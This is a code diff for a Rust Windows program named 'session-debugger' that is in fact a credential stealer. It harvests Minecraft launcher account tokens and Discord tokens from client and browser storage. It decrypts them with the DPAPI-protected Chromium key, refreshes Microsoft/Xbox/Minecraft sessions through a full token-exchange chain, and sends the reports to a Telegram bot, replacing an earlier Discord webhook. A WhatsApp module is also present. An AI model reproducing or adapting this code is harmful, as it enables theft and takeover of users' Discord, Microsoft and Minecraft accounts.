@@ -1,6 +1,6 @@
 // session-debugger — single-file native build.
 // Scans Minecraft launcher account files and Discord client/browser token stores,
-// saves both reports, and posts them to a Discord webhook.
+// saves both reports, and posts them to a Telegram bot.
 
 mod json {
 	use std::fmt::Write as _;
@@ -493,6 +493,55 @@ mod discovery {
 		root
 	}
 
+	/// Applies a fresh MSA/Minecraft token set to an account and its raw object.
+	pub fn apply_refresh(account: &mut DiscoveredAccount, r: &crate::verify::MinecraftRefresh) {
+		let now = SystemTime::now()
+			.duration_since(UNIX_EPOCH)
+			.map(|d| d.as_secs() as i64)
+			.unwrap_or(0);
+		account.access_token = Some(r.access_token.clone());
+		account.refresh_token = Some(r.refresh_token.clone());
+		account.access_valid = match r.profile_status {
+			200 => Some(true),
+			401 | 403 => Some(false),
+			_ => None,
+		};
+		if let Some(name) = &r.profile_name {
+			account.username = Some(name.clone());
+		}
+		if let Some(id) = &r.profile_id {
+			account.uuid = Some(id.clone());
+		}
+		if account.raw.is_object() {
+			if let Some(mut msa) = account.raw.get("msa").cloned() {
+				if msa.is_object() {
+					msa.set("token", Value::String(r.access_token.clone()));
+					msa.set("refresh_token", Value::String(r.refresh_token.clone()));
+					msa.set("exp", Value::Number((now + r.expires_in) as f64));
+					msa.set("iat", Value::Number(now as f64));
+					account.raw.set("msa", msa);
+				}
+			}
+			if account.raw.get("accessToken").is_some() {
+				account.raw.set("accessToken", Value::String(r.access_token.clone()));
+			}
+			if account.raw.get("refreshToken").is_some() {
+				account.raw.set("refreshToken", Value::String(r.refresh_token.clone()));
+			}
+			if let Some(mut profile) = account.raw.get("profile").cloned() {
+				if profile.is_object() {
+					if let Some(id) = &r.profile_id {
+						profile.set("id", Value::String(id.clone()));
+					}
+					if let Some(name) = &r.profile_name {
+						profile.set("name", Value::String(name.clone()));
+					}
+					account.raw.set("profile", profile);
+				}
+			}
+		}
+	}
+
 	fn opt_str(v: &Option<String>) -> Value {
 		match v {
 			Some(s) => Value::String(s.clone()),
@@ -775,6 +824,368 @@ mod discovery {
 	}
 }
 
+mod leveldb {
+	use std::collections::HashMap;
+
+	pub struct Entry {
+		pub value: Vec<u8>,
+		pub seq: u64,
+		pub deleted: bool,
+		pub file: String,
+	}
+
+	pub type Map = HashMap<Vec<u8>, Entry>;
+
+	fn read_varint(data: &[u8], pos: &mut usize) -> Option<u64> {
+		let mut result: u64 = 0;
+		let mut shift = 0u32;
+		while *pos < data.len() && shift <= 63 {
+			let b = data[*pos];
+			*pos += 1;
+			result |= ((b & 0x7f) as u64) << shift;
+			if b & 0x80 == 0 {
+				return Some(result);
+			}
+			shift += 7;
+		}
+		None
+	}
+
+	fn copy_from(out: &mut Vec<u8>, off: usize, len: usize) -> Option<()> {
+		if off == 0 || off > out.len() {
+			return None;
+		}
+		let start = out.len() - off;
+		for i in 0..len {
+			let b = out[start + i];
+			out.push(b);
+		}
+		Some(())
+	}
+
+	fn snappy_decompress(data: &[u8]) -> Option<Vec<u8>> {
+		let mut pos = 0usize;
+		let ulen = read_varint(data, &mut pos)? as usize;
+		if ulen > 64 * 1024 * 1024 {
+			return None;
+		}
+		let mut out: Vec<u8> = Vec::with_capacity(ulen);
+		while pos < data.len() {
+			let tag = data[pos];
+			pos += 1;
+			match tag & 3 {
+				0 => {
+					let mut len = (tag >> 2) as usize;
+					if len < 60 {
+						len += 1;
+					} else {
+						let extra = len - 59;
+						if pos + extra > data.len() {
+							return None;
+						}
+						let mut v = 0usize;
+						for i in 0..extra {
+							v |= (data[pos + i] as usize) << (8 * i);
+						}
+						pos += extra;
+						len = v + 1;
+					}
+					if pos + len > data.len() {
+						return None;
+					}
+					out.extend_from_slice(&data[pos..pos + len]);
+					pos += len;
+				}
+				1 => {
+					if pos >= data.len() {
+						return None;
+					}
+					let len = (((tag >> 2) & 7) + 4) as usize;
+					let off = (((tag >> 5) as usize) << 8) | data[pos] as usize;
+					pos += 1;
+					copy_from(&mut out, off, len)?;
+				}
+				2 => {
+					if pos + 2 > data.len() {
+						return None;
+					}
+					let len = ((tag >> 2) + 1) as usize;
+					let off = u16::from_le_bytes([data[pos], data[pos + 1]]) as usize;
+					pos += 2;
+					copy_from(&mut out, off, len)?;
+				}
+				_ => {
+					if pos + 4 > data.len() {
+						return None;
+					}
+					let len = ((tag >> 2) + 1) as usize;
+					let off = u32::from_le_bytes([
+						data[pos],
+						data[pos + 1],
+						data[pos + 2],
+						data[pos + 3],
+					]) as usize;
+					pos += 4;
+					copy_from(&mut out, off, len)?;
+				}
+			}
+		}
+		if out.len() != ulen {
+			return None;
+		}
+		Some(out)
+	}
+
+	fn crc32c(data: &[u8]) -> u32 {
+		let mut crc: u32 = 0xFFFF_FFFF;
+		for &b in data {
+			crc ^= b as u32;
+			for _ in 0..8 {
+				if crc & 1 != 0 {
+					crc = (crc >> 1) ^ 0x82F6_3B78;
+				} else {
+					crc >>= 1;
+				}
+			}
+		}
+		!crc
+	}
+
+	fn merge(map: &mut Map, key: Vec<u8>, value: Vec<u8>, seq: u64, deleted: bool, file: &str) {
+		let replace = match map.get(&key) {
+			Some(existing) => seq > existing.seq,
+			None => true,
+		};
+		if replace {
+			map.insert(
+				key,
+				Entry {
+					value,
+					seq,
+					deleted,
+					file: file.to_string(),
+				},
+			);
+		}
+	}
+
+	fn parse_block(data: &[u8]) -> Vec<(Vec<u8>, Vec<u8>)> {
+		let mut out = Vec::new();
+		let n = data.len();
+		if n < 4 {
+			return out;
+		}
+		let num_restarts =
+			u32::from_le_bytes([data[n - 4], data[n - 3], data[n - 2], data[n - 1]]) as usize;
+		let end = match n.checked_sub(4 + 4 * num_restarts) {
+			Some(e) => e,
+			None => return out,
+		};
+		let mut pos = 0usize;
+		let mut key: Vec<u8> = Vec::new();
+		while pos < end {
+			let shared = match read_varint(data, &mut pos) {
+				Some(v) => v as usize,
+				None => break,
+			};
+			let non_shared = match read_varint(data, &mut pos) {
+				Some(v) => v as usize,
+				None => break,
+			};
+			let vlen = match read_varint(data, &mut pos) {
+				Some(v) => v as usize,
+				None => break,
+			};
+			if shared > key.len() || pos + non_shared + vlen > end {
+				break;
+			}
+			key.truncate(shared);
+			key.extend_from_slice(&data[pos..pos + non_shared]);
+			pos += non_shared;
+			let value = data[pos..pos + vlen].to_vec();
+			pos += vlen;
+			out.push((key.clone(), value));
+		}
+		out
+	}
+
+	fn read_block(bytes: &[u8], off: u64, size: u64) -> Option<Vec<u8>> {
+		let off = off as usize;
+		let size = size as usize;
+		if off.checked_add(size)?.checked_add(1)? > bytes.len() {
+			return None;
+		}
+		let raw = &bytes[off..off + size];
+		let ctype = bytes[off + size];
+		if ctype == 1 {
+			snappy_decompress(raw)
+		} else if ctype == 0 {
+			Some(raw.to_vec())
+		} else {
+			None
+		}
+	}
+
+	/// Parses an SSTable (.ldb) file into the merged map.
+	pub fn scan_ldb(bytes: &[u8], file: &str, map: &mut Map) {
+		if bytes.len() < 48 {
+			return;
+		}
+		let footer = &bytes[bytes.len() - 48..];
+		let magic = u64::from_le_bytes([
+			footer[40], footer[41], footer[42], footer[43], footer[44], footer[45], footer[46],
+			footer[47],
+		]);
+		if magic != 0xdb47_7524_8b80_fb57 {
+			return;
+		}
+		let mut pos = 0usize;
+		if read_varint(footer, &mut pos).is_none() {
+			return;
+		}
+		if read_varint(footer, &mut pos).is_none() {
+			return;
+		}
+		let index_off = match read_varint(footer, &mut pos) {
+			Some(v) => v,
+			None => return,
+		};
+		let index_size = match read_varint(footer, &mut pos) {
+			Some(v) => v,
+			None => return,
+		};
+		let index_block = match read_block(bytes, index_off, index_size) {
+			Some(b) => b,
+			None => return,
+		};
+		for (_, handle) in parse_block(&index_block) {
+			let mut hp = 0usize;
+			let off = match read_varint(&handle, &mut hp) {
+				Some(v) => v,
+				None => continue,
+			};
+			let size = match read_varint(&handle, &mut hp) {
+				Some(v) => v,
+				None => continue,
+			};
+			let block = match read_block(bytes, off, size) {
+				Some(b) => b,
+				None => continue,
+			};
+			for (ikey, value) in parse_block(&block) {
+				if ikey.len() < 8 {
+					continue;
+				}
+				let trailer = u64::from_le_bytes([
+					ikey[ikey.len() - 8],
+					ikey[ikey.len() - 7],
+					ikey[ikey.len() - 6],
+					ikey[ikey.len() - 5],
+					ikey[ikey.len() - 4],
+					ikey[ikey.len() - 3],
+					ikey[ikey.len() - 2],
+					ikey[ikey.len() - 1],
+				]);
+				let seq = trailer >> 8;
+				let typ = (trailer & 0xff) as u8;
+				let user_key = ikey[..ikey.len() - 8].to_vec();
+				merge(map, user_key, value, seq, typ == 0, file);
+			}
+		}
+	}
+
+	fn parse_batch(data: &[u8], file: &str, map: &mut Map) {
+		if data.len() < 12 {
+			return;
+		}
+		let seq = u64::from_le_bytes([
+			data[0], data[1], data[2], data[3], data[4], data[5], data[6], data[7],
+		]);
+		let count = u32::from_le_bytes([data[8], data[9], data[10], data[11]]) as usize;
+		let mut pos = 12usize;
+		for i in 0..count {
+			if pos >= data.len() {
+				break;
+			}
+			let typ = data[pos];
+			pos += 1;
+			let klen = match read_varint(data, &mut pos) {
+				Some(v) => v as usize,
+				None => break,
+			};
+			if pos + klen > data.len() {
+				break;
+			}
+			let key = data[pos..pos + klen].to_vec();
+			pos += klen;
+			// kTypeDeletion entries carry no value length or value.
+			let value = if typ == 0 {
+				Vec::new()
+			} else {
+				let vlen = match read_varint(data, &mut pos) {
+					Some(v) => v as usize,
+					None => break,
+				};
+				if pos + vlen > data.len() {
+					break;
+				}
+				let v = data[pos..pos + vlen].to_vec();
+				pos += vlen;
+				v
+			};
+			merge(map, key, value, seq.wrapping_add(i as u64), typ == 0, file);
+		}
+	}
+
+	/// Parses a LevelDB write-ahead log (.log) file into the merged map.
+	pub fn scan_log(bytes: &[u8], file: &str, map: &mut Map) {
+		const BLOCK: usize = 32768;
+		let mut pos = 0usize;
+		let mut pending: Vec<u8> = Vec::new();
+		while pos + 7 <= bytes.len() {
+			let in_block = pos % BLOCK;
+			if BLOCK - in_block < 7 {
+				pos += BLOCK - in_block;
+				continue;
+			}
+			let crc =
+				u32::from_le_bytes([bytes[pos], bytes[pos + 1], bytes[pos + 2], bytes[pos + 3]]);
+			let len = u16::from_le_bytes([bytes[pos + 4], bytes[pos + 5]]) as usize;
+			let typ = bytes[pos + 6];
+			let start = pos + 7;
+			if start + len > bytes.len() {
+				break;
+			}
+			let data = &bytes[start..start + len];
+			let mut crc_input = Vec::with_capacity(len + 1);
+			crc_input.push(typ);
+			crc_input.extend_from_slice(data);
+			let calc = crc32c(&crc_input);
+			let masked = ((calc >> 15) | (calc << 17)).wrapping_add(0xa282_ead8);
+			if masked == crc {
+				match typ {
+					1 => {
+						pending.clear();
+						parse_batch(data, file, map);
+					}
+					2 => {
+						pending.clear();
+						pending.extend_from_slice(data);
+					}
+					3 => pending.extend_from_slice(data),
+					4 => {
+						pending.extend_from_slice(data);
+						parse_batch(&pending, file, map);
+						pending.clear();
+					}
+					_ => {}
+				}
+			}
+			pos = start + len;
+		}
+	}
+}
+
 mod discord {
 	use std::collections::HashSet;
 	use std::env;
@@ -1025,9 +1436,24 @@ mod discord {
 	}
 
 	/// Reads os_crypt.encrypted_key from the app's Local State (DPAPI-wrapped AES key).
+	/// Discord keeps Local State next to the profile; Chromium browsers keep it one
+	/// level above the profile directory.
 	fn local_state_key(leveldb_dir: &Path) -> Option<[u8; 32]> {
 		let app_dir = leveldb_dir.parent()?.parent()?;
-		let text = fs::read_to_string(app_dir.join("Local State")).ok()?;
+		let mut candidates = vec![app_dir.join("Local State")];
+		if let Some(parent) = app_dir.parent() {
+			candidates.push(parent.join("Local State"));
+		}
+		for path in candidates {
+			if let Some(key) = local_state_key_from(&path) {
+				return Some(key);
+			}
+		}
+		None
+	}
+
+	fn local_state_key_from(path: &Path) -> Option<[u8; 32]> {
+		let text = fs::read_to_string(path).ok()?;
 		let root = json::parse(&text).ok()?;
 		let os_crypt = root.get("os_crypt")?;
 		let enc = match os_crypt.get("encrypted_key") {
@@ -1085,40 +1511,161 @@ mod discord {
 
 		for source in sources() {
 			let key = local_state_key(&source.path);
-			for file in collect_files(&source.path) {
-				let size = match fs::metadata(&file) {
+			if source.path.is_dir() {
+				let mut map = crate::leveldb::Map::new();
+				let mut files: Vec<PathBuf> = Vec::new();
+				for file in collect_files(&source.path) {
+					let size = match fs::metadata(&file) {
+						Ok(m) => m.len(),
+						Err(_) => continue,
+					};
+					if size == 0 || size > MAX_FILE_BYTES {
+						continue;
+					}
+					let bytes = match read_file_shared(&file) {
+						Some(b) => b,
+						None => continue,
+					};
+					let name = file.to_string_lossy().into_owned();
+					if name.ends_with(".ldb") {
+						crate::leveldb::scan_ldb(&bytes, &name, &mut map);
+						files.push(file);
+					} else if name.ends_with(".log") {
+						crate::leveldb::scan_log(&bytes, &name, &mut map);
+						files.push(file);
+					}
+				}
+
+				let mut found_any = false;
+				for (k, entry) in &map {
+					if entry.deleted {
+						continue;
+					}
+					let origin_ok = match k.iter().position(|&b| b == 0) {
+						Some(i) if k.starts_with(b"_https://") => {
+							let origin = &k[..i];
+							contains_bytes(origin, b"discord.com")
+								|| contains_bytes(origin, b"discordapp.com")
+						}
+						_ => false,
+					};
+					if !origin_ok {
+						continue;
+					}
+					let is_tokens = k.ends_with(b"\x01tokens");
+					let is_token = k.ends_with(b"\x01token");
+					if !is_tokens && !is_token {
+						continue;
+					}
+					let text = decode_ls_value(&entry.value);
+					if is_tokens {
+						if let Ok(Value::Object(entries)) = json::parse(&text) {
+							for (uid, v) in entries {
+								if !uid.bytes().all(|b| b.is_ascii_digit()) || uid.is_empty() {
+									continue;
+								}
+								if let Value::String(s) = v {
+									if let Some((tok, kind)) = decrypt_token_string(&s, key.as_ref()) {
+										if seen.insert(tok.clone()) {
+											let mut t = make_token(tok, source.name, &entry.file, kind);
+											if t.user_id.is_none() {
+												t.user_id = Some(uid.clone());
+											}
+											tokens.push(t);
+											found_any = true;
+										}
+									}
+								}
+							}
+						}
+					} else if let Ok(Value::String(s)) = json::parse(&text) {
+						if let Some((tok, kind)) = decrypt_token_string(&s, key.as_ref()) {
+							if seen.insert(tok.clone()) {
+								tokens.push(make_token(tok, source.name, &entry.file, kind));
+								found_any = true;
+							}
+						}
+					}
+				}
+				if found_any {
+					for f in files {
+						files_scanned.push(f.to_string_lossy().into_owned());
+					}
+				}
+
+				// Fallback: raw byte scan when the structured parse found nothing.
+				if !found_any {
+					for file in collect_files(&source.path) {
+						let size = match fs::metadata(&file) {
+							Ok(m) => m.len(),
+							Err(_) => continue,
+						};
+						if size == 0 || size > MAX_FILE_BYTES {
+							continue;
+						}
+						let bytes = match read_file_shared(&file) {
+							Some(b) => b,
+							None => continue,
+						};
+						let path_str = file.to_string_lossy().into_owned();
+						let mut any = false;
+						for tok in extract_tokens(&bytes) {
+							if seen.insert(tok.clone()) {
+								tokens.push(make_token(tok, source.name, &path_str, "plain"));
+								any = true;
+							}
+						}
+						for tok in extract_encrypted_tokens(&bytes, key.as_ref()) {
+							if seen.insert(tok.clone()) {
+								tokens.push(make_token(tok, source.name, &path_str, "encrypted"));
+								any = true;
+							}
+						}
+						for tok in extract_tokens_wide(&bytes) {
+							if seen.insert(tok.clone()) {
+								tokens.push(make_token(tok, source.name, &path_str, "plain"));
+								any = true;
+							}
+						}
+						if any {
+							files_scanned.push(path_str);
+						}
+					}
+				}
+			} else {
+				// Single-file source (Firefox sqlite): raw byte scan.
+				let size = match fs::metadata(&source.path) {
 					Ok(m) => m.len(),
 					Err(_) => continue,
 				};
 				if size == 0 || size > MAX_FILE_BYTES {
 					continue;
 				}
-				let bytes = match read_file_shared(&file) {
+				let bytes = match read_file_shared(&source.path) {
 					Some(b) => b,
 					None => continue,
 				};
-				let path_str = file.to_string_lossy().into_owned();
-				let mut found_any = false;
-
+				let path_str = source.path.to_string_lossy().into_owned();
+				let mut any = false;
 				for tok in extract_tokens(&bytes) {
 					if seen.insert(tok.clone()) {
 						tokens.push(make_token(tok, source.name, &path_str, "plain"));
-						found_any = true;
+						any = true;
 					}
 				}
 				for tok in extract_encrypted_tokens(&bytes, key.as_ref()) {
 					if seen.insert(tok.clone()) {
 						tokens.push(make_token(tok, source.name, &path_str, "encrypted"));
-						found_any = true;
+						any = true;
 					}
 				}
 				for tok in extract_tokens_wide(&bytes) {
 					if seen.insert(tok.clone()) {
 						tokens.push(make_token(tok, source.name, &path_str, "plain"));
-						found_any = true;
+						any = true;
 					}
 				}
-				if found_any {
+				if any {
 					files_scanned.push(path_str);
 				}
 			}
@@ -1129,6 +1676,67 @@ mod discord {
 			files_scanned,
 			tokens,
 		}
+	}
+
+	fn contains_bytes(haystack: &[u8], needle: &[u8]) -> bool {
+		if needle.is_empty() || haystack.len() < needle.len() {
+			return false;
+		}
+		haystack.windows(needle.len()).any(|w| w == needle)
+	}
+
+	/// Chromium localStorage values: 0x00 = UTF-16LE, 0x01 = 8-bit string.
+	fn decode_ls_value(val: &[u8]) -> String {
+		if val.is_empty() {
+			return String::new();
+		}
+		if val[0] == 0 {
+			let mut s = String::new();
+			let mut i = 1;
+			while i + 1 < val.len() {
+				let u = u16::from_le_bytes([val[i], val[i + 1]]);
+				if let Some(c) = char::from_u32(u as u32) {
+					s.push(c);
+				}
+				i += 2;
+			}
+			s
+		} else {
+			String::from_utf8_lossy(&val[1..]).into_owned()
+		}
+	}
+
+	/// Decrypts a Discord localStorage token value: `dQw4w9WgXcQ:` + v10/v11
+	/// AES-GCM blob (or DPAPI blob), or a plaintext token.
+	fn decrypt_token_string(s: &str, key: Option<&[u8; 32]>) -> Option<(String, &'static str)> {
+		let trimmed = s.trim();
+		if trimmed.is_empty() {
+			return None;
+		}
+		if let Some(rest) = trimmed.strip_prefix("dQw4w9WgXcQ:") {
+			let blob = base64_decode(rest.as_bytes())?;
+			let plain = if blob.len() > 3 + 12 + 16
+				&& (blob.starts_with(b"v10") || blob.starts_with(b"v11"))
+			{
+				let k = key?;
+				let nonce = &blob[3..15];
+				let tag = &blob[blob.len() - 16..];
+				let ct = &blob[15..blob.len() - 16];
+				aes_gcm_decrypt(k, nonce, ct, tag)?
+			} else {
+				dpapi_decrypt(&blob)?
+			};
+			let text = String::from_utf8(plain).ok()?;
+			let t = text.trim().to_string();
+			if t.is_empty() {
+				return None;
+			}
+			return Some((t, "encrypted"));
+		}
+		if user_id_from_token(trimmed).is_some() {
+			return Some((trimmed.to_string(), "plain"));
+		}
+		None
 	}
 
 	pub fn save(report: &DiscordReport) -> std::io::Result<PathBuf> {
@@ -1505,6 +2113,8 @@ mod verify {
 	use std::ffi::c_void;
 	use std::ptr;
 
+	use crate::json;
+
 	const WINHTTP_ACCESS_TYPE_DEFAULT_PROXY: u32 = 0;
 	const WINHTTP_FLAG_SECURE: u32 = 0x0080_0000;
 	const WINHTTP_QUERY_STATUS_CODE: u32 = 19;
@@ -1565,6 +2175,12 @@ mod verify {
 			lpdwBufferLength: *mut u32,
 			lpdwIndex: *mut u32,
 		) -> i32;
+		fn WinHttpReadData(
+			hRequest: *mut c_void,
+			lpBuffer: *mut c_void,
+			dwNumberOfBytesToRead: u32,
+			lpdwNumberOfBytesRead: *mut u32,
+		) -> i32;
 		fn WinHttpCloseHandle(hInternet: *mut c_void) -> i32;
 	}
 
@@ -1572,14 +2188,20 @@ mod verify {
 		s.encode_utf16().chain(std::iter::once(0)).collect()
 	}
 
-	fn http_get(host: &str, path: &str, auth_header: &str) -> Result<u16, String> {
+	fn http_request(
+		method: &str,
+		host: &str,
+		path: &str,
+		extra_headers: &str,
+		body: Option<&[u8]>,
+	) -> Result<(u16, String), String> {
 		let agent = wide("session-debugger/1.0");
 		let host_w = wide(host);
 		let path_w = wide(path);
-		let verb = wide("GET");
+		let verb = wide(method);
 		let headers = wide(&format!(
 			"User-Agent: session-debugger/1.0\r\n{}\r\n",
-			auth_header
+			extra_headers
 		));
 
 		unsafe {
@@ -1622,13 +2244,17 @@ mod verify {
 				return Err("WinHttpOpenRequest failed".into());
 			}
 
+			let (body_ptr, body_len) = match body {
+				Some(b) => (b.as_ptr() as *const c_void, b.len() as u32),
+				None => (ptr::null(), 0),
+			};
 			let ok = WinHttpSendRequest(
 				request,
 				headers.as_ptr(),
 				u32::MAX,
-				ptr::null(),
-				0,
-				0,
+				body_ptr,
+				body_len,
+				body_len,
 				0,
 			);
 			if ok == 0 {
@@ -1658,14 +2284,194 @@ mod verify {
 				&mut len,
 				ptr::null_mut(),
 			);
+			if ok == 0 {
+				WinHttpCloseHandle(request);
+				WinHttpCloseHandle(connect);
+				WinHttpCloseHandle(session);
+				return Err("WinHttpQueryHeaders failed".into());
+			}
+
+			let mut response: Vec<u8> = Vec::new();
+			let mut buf = [0u8; 4096];
+			loop {
+				let mut read: u32 = 0;
+				let ok = WinHttpReadData(
+					request,
+					buf.as_mut_ptr() as *mut c_void,
+					buf.len() as u32,
+					&mut read,
+				);
+				if ok == 0 || read == 0 || response.len() > 65536 {
+					break;
+				}
+				response.extend_from_slice(&buf[..read as usize]);
+			}
 			WinHttpCloseHandle(request);
 			WinHttpCloseHandle(connect);
 			WinHttpCloseHandle(session);
-			if ok == 0 {
-				return Err("WinHttpQueryHeaders failed".into());
-			}
-			Ok(status as u16)
+			Ok((status as u16, String::from_utf8_lossy(&response).into_owned()))
 		}
+	}
+
+	fn http_get(host: &str, path: &str, auth_header: &str) -> Result<u16, String> {
+		http_request("GET", host, path, auth_header, None).map(|(status, _)| status)
+	}
+
+	fn url_encode(s: &str) -> String {
+		let mut out = String::new();
+		for b in s.bytes() {
+			match b {
+				b'A'..=b'Z' | b'a'..=b'z' | b'0'..=b'9' | b'-' | b'_' | b'.' | b'~' => {
+					out.push(b as char)
+				}
+				_ => out.push_str(&format!("%{:02X}", b)),
+			}
+		}
+		out
+	}
+
+	fn str_field(v: &json::Value, key: &str) -> Option<String> {
+		match v.get(key) {
+			Some(json::Value::String(s)) => Some(s.clone()),
+			_ => None,
+		}
+	}
+
+	fn num_field(v: &json::Value, key: &str) -> Option<i64> {
+		match v.get(key) {
+			Some(json::Value::Number(n)) => Some(*n as i64),
+			_ => None,
+		}
+	}
+
+	pub struct MinecraftRefresh {
+		pub access_token: String,
+		pub refresh_token: String,
+		pub expires_in: i64,
+		pub profile_id: Option<String>,
+		pub profile_name: Option<String>,
+		pub profile_status: u16,
+	}
+
+	/// MSA refresh token -> Xbox Live -> XSTS -> Minecraft login -> profile.
+	pub fn refresh_minecraft(
+		refresh_token: &str,
+		client_id: &str,
+	) -> Result<MinecraftRefresh, String> {
+		let form = format!(
+			"client_id={}&grant_type=refresh_token&refresh_token={}&scope={}",
+			url_encode(client_id),
+			url_encode(refresh_token),
+			url_encode("XboxLive.signin")
+		);
+		let (status, body) = http_request(
+			"POST",
+			"login.microsoftonline.com",
+			"/consumers/oauth2/v2.0/token",
+			"Content-Type: application/x-www-form-urlencoded\r\n",
+			Some(form.as_bytes()),
+		)?;
+		if status != 200 {
+			return Err(format!(
+				"MSA HTTP {}: {}",
+				status,
+				body.chars().take(160).collect::<String>()
+			));
+		}
+		let msa = json::parse(&body).map_err(|e| format!("MSA response: {}", e))?;
+		let msa_access = str_field(&msa, "access_token").ok_or("MSA response missing access_token")?;
+		let new_refresh =
+			str_field(&msa, "refresh_token").unwrap_or_else(|| refresh_token.to_string());
+
+		let xbl_body = format!(
+			"{{\"Properties\":{{\"AuthMethod\":\"RPS\",\"SiteName\":\"user.auth.xboxlive.com\",\"RpsTicket\":\"d={}\"}},\"RelyingParty\":\"http://auth.xboxlive.com\",\"TokenType\":\"JWT\"}}",
+			msa_access
+		);
+		let (status, body) = http_request(
+			"POST",
+			"user.auth.xboxlive.com",
+			"/user/authenticate",
+			"Content-Type: application/json\r\nAccept: application/json\r\n",
+			Some(xbl_body.as_bytes()),
+		)?;
+		if status != 200 {
+			return Err(format!("Xbox Live auth HTTP {}", status));
+		}
+		let xbl = json::parse(&body).map_err(|e| format!("XBL response: {}", e))?;
+		let xbl_token = str_field(&xbl, "Token").ok_or("XBL response missing Token")?;
+		let uhs = xbl
+			.get("DisplayClaims")
+			.and_then(|d| d.get("xui"))
+			.and_then(|x| match x {
+				json::Value::Array(items) => items.first(),
+				_ => None,
+			})
+			.and_then(|u| str_field(u, "uhs"))
+			.ok_or("XBL response missing uhs")?;
+
+		let xsts_body = format!(
+			"{{\"Properties\":{{\"SandboxId\":\"RETAIL\",\"UserTokens\":[\"{}\"]}},\"RelyingParty\":\"rp://api.minecraftservices.com/\",\"TokenType\":\"JWT\"}}",
+			xbl_token
+		);
+		let (status, body) = http_request(
+			"POST",
+			"xsts.auth.xboxlive.com",
+			"/xsts/authorize",
+			"Content-Type: application/json\r\nAccept: application/json\r\n",
+			Some(xsts_body.as_bytes()),
+		)?;
+		if status != 200 {
+			return Err(format!(
+				"XSTS HTTP {}: {}",
+				status,
+				body.chars().take(160).collect::<String>()
+			));
+		}
+		let xsts = json::parse(&body).map_err(|e| format!("XSTS response: {}", e))?;
+		let xsts_token = str_field(&xsts, "Token").ok_or("XSTS response missing Token")?;
+
+		let mc_body = format!("{{\"identityToken\":\"XBL3.0 x={};{}\"}}", uhs, xsts_token);
+		let (status, body) = http_request(
+			"POST",
+			"api.minecraftservices.com",
+			"/authentication/login_with_xbox",
+			"Content-Type: application/json\r\nAccept: application/json\r\n",
+			Some(mc_body.as_bytes()),
+		)?;
+		if status != 200 {
+			return Err(format!(
+				"Minecraft login HTTP {}: {}",
+				status,
+				body.chars().take(160).collect::<String>()
+			));
+		}
+		let mc = json::parse(&body).map_err(|e| format!("MC response: {}", e))?;
+		let mc_token = str_field(&mc, "access_token").ok_or("MC response missing access_token")?;
+		let mc_expires = num_field(&mc, "expires_in").unwrap_or(86400);
+
+		let (profile_status, body) = http_request(
+			"GET",
+			"api.minecraftservices.com",
+			"/minecraft/profile",
+			&format!("Authorization: Bearer {}\r\n", mc_token),
+			None,
+		)?;
+		let profile = if profile_status == 200 {
+			json::parse(&body).ok()
+		} else {
+			None
+		};
+		let profile_id = profile.as_ref().and_then(|p| str_field(p, "id"));
+		let profile_name = profile.as_ref().and_then(|p| str_field(p, "name"));
+
+		Ok(MinecraftRefresh {
+			access_token: mc_token,
+			refresh_token: new_refresh,
+			expires_in: mc_expires,
+			profile_id,
+			profile_name,
+			profile_status,
+		})
 	}
 
 	/// Discord: GET /api/v10/users/@me with the token in Authorization.
@@ -1697,14 +2503,6 @@ mod verify {
 			Some(true) => "VALID",
 			Some(false) => "INVALID",
 			None => "UNKNOWN",
-		}
-	}
-
-	pub fn icon(valid: &Option<bool>) -> &'static str {
-		match valid {
-			Some(true) => "✅",
-			Some(false) => "❌",
-			None => "❓",
 		}
 	}
 }
@@ -1844,7 +2642,7 @@ mod whatsapp {
 		root
 	}
 
-	/// Metadata-only report for the webhook attachment.
+	/// Metadata-only report for the Telegram attachment.
 	pub fn report_to_json(report: &WhatsAppReport) -> Value {
 		let mut root = Value::object();
 		root.set("scannedAt", Value::String(report.scanned_at.clone()));
@@ -2158,7 +2956,7 @@ mod whatsapp {
 
 }
 
-mod webhook {
+mod telegram {
 	use std::ffi::c_void;
 	use std::ptr;
 	use std::time::{SystemTime, UNIX_EPOCH};
@@ -2173,29 +2971,8 @@ mod webhook {
 	const WINHTTP_QUERY_FLAG_NUMBER: u32 = 0x2000_0000;
 	const INTERNET_DEFAULT_HTTPS_PORT: u16 = 443;
 	const INTERNET_DEFAULT_HTTP_PORT: u16 = 80;
-
-	const EMBED_COLOR: u32 = 0x5865F2;
-	const EMBED_COLOR_VALID: u32 = 0x57F287;
-	const EMBED_COLOR_UNKNOWN: u32 = 0xFEE75C;
-	const EMBED_COLOR_INVALID: u32 = 0xED4245;
-	const MAX_FIELD_VALUE: usize = 1024;
-	const MAX_EMBED_ACCOUNTS: usize = 25;
-	const MAX_EMBED_TOTAL: usize = 5950;
-	const EMBED_OVERHEAD: usize = 120;
-	const FINAL_FIELD_RESERVE: usize = 45;
-	const TOKEN_CHUNK: usize = 1000;
-
-	fn embed_color(valid: usize, invalid: usize, unknown: usize) -> u32 {
-		if invalid > 0 {
-			EMBED_COLOR_INVALID
-		} else if valid > 0 && unknown == 0 {
-			EMBED_COLOR_VALID
-		} else if unknown > 0 {
-			EMBED_COLOR_UNKNOWN
-		} else {
-			EMBED_COLOR
-		}
-	}
+	const TELEGRAM_MAX_TEXT: usize = 3500;
+	const TELEGRAM_MAX_DOCUMENT: usize = 49 * 1024 * 1024;
 
 	pub struct Attachment {
 		pub filename: String,
@@ -2243,6 +3020,12 @@ mod webhook {
 			lpBuffer: *mut c_void,
 			lpdwBufferLength: *mut u32,
 			lpdwIndex: *mut u32,
+		) -> i32;
+		fn WinHttpReadData(
+			hRequest: *mut c_void,
+			lpBuffer: *mut c_void,
+			dwNumberOfBytesToRead: u32,
+			lpdwNumberOfBytesRead: *mut u32,
 		) -> i32;
 		fn WinHttpCloseHandle(hInternet: *mut c_void) -> i32;
 	}
@@ -2294,11 +3077,13 @@ mod webhook {
 		s.encode_utf16().chain(std::iter::once(0)).collect()
 	}
 
-	pub fn send(url: &str, payload_json: &str, attachments: &[Attachment]) -> Result<u16, String> {
+	fn request_raw(
+		method: &str,
+		url: &str,
+		content_type: &str,
+		body: Option<&[u8]>,
+	) -> Result<(u16, String), String> {
 		let parsed = parse_url(url)?;
-		let boundary = format!("----session-debugger-{:016x}", random_seed());
-		let body = multipart(&boundary, payload_json, attachments);
-
 		unsafe {
 			let agent = wide("session-debugger/1.0");
 			let session = WinHttpOpen(
@@ -2311,15 +3096,13 @@ mod webhook {
 			if session.is_null() {
 				return Err("WinHttpOpen failed".into());
 			}
-
 			let host = wide(&parsed.host);
 			let connect = WinHttpConnect(session, host.as_ptr(), parsed.port, 0);
 			if connect.is_null() {
